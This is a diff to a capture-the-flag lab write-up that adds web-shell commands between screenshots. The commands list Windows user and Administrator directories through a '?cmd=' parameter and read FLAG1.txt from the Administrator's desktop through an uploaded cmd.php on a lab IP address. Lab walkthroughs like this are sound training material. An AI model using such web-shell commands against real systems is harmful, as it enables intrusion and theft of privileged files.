@@ -88,16 +88,24 @@ Obtain the greatest privilege and locate the flag.
 
 <img width="773" height="226" alt="image" src="https://github.com/user-attachments/assets/c828dec6-cbd4-4637-a9bc-15169d8470f0" />
 
+?cmd=dir C:\Users
+
 
 <img width="770" height="291" alt="image" src="https://github.com/user-attachments/assets/8e50d646-5874-425f-920c-993cd32c475d" />
+
+?cmd=dir C:\Users\Administrator\
 
 
 <img width="776" height="113" alt="image" src="https://github.com/user-attachments/assets/416ece66-f134-4c86-9245-0d6d5c961556" />
 
 
 
+
+
 <img width="775" height="100" alt="image" src="https://github.com/user-attachments/assets/42feb23e-22d7-4cfe-8466-29f96e5aa345" />
 
+?cmd=dir C:\Users\Administrator\Desktop
+http://10.150.150.11/upload/11/cmd.php?cmd=type C:\Users\Administrator\Desktop\FLAG1.txt
 
 <img width="773" height="493" alt="image" src="https://github.com/user-attachments/assets/00c71610-612f-451d-81ae-5467405617dc" />
 
